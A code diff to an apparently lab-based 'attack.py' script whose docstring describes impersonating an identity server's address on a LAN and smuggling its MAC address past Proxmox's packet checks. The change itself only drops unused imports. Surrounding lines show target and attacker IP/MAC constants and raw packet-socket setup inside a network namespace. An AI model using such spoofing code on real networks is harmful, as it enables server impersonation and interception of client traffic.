@@ -7,7 +7,7 @@ identity-server's address. Prints who answers a LAN client at that address:
   attack.py mac   identity-server's MAC address, smuggled out in packets of an
                   open connection, which Proxmox accepts before it checks them
 """
-import re, socket, struct, subprocess, sys, threading, time
+import socket, struct, subprocess, sys, threading, time
 
 VICTIM, VICTIM_MAC = "10.1.0.145", "bc:24:11:00:01:12"
 OWN, OWN_MAC, CLIENT, CLIENT_MAC = "10.1.0.200", "bc:24:11:00:01:09", "10.1.0.50", "02:00:00:00:00:50"
@@ -24,7 +24,7 @@ def checksum(data):
     return ~total & 0xFFFF
 
 def raw_socket():  # in podman-server's network namespace
-    import ctypes, os
+    import ctypes
     with open("/run/netns/podman") as namespace:
         if ctypes.CDLL(None, use_errno=True).setns(namespace.fileno(), 0x40000000): raise OSError("setns")
     sock = socket.socket(socket.AF_PACKET, socket.SOCK_RAW)
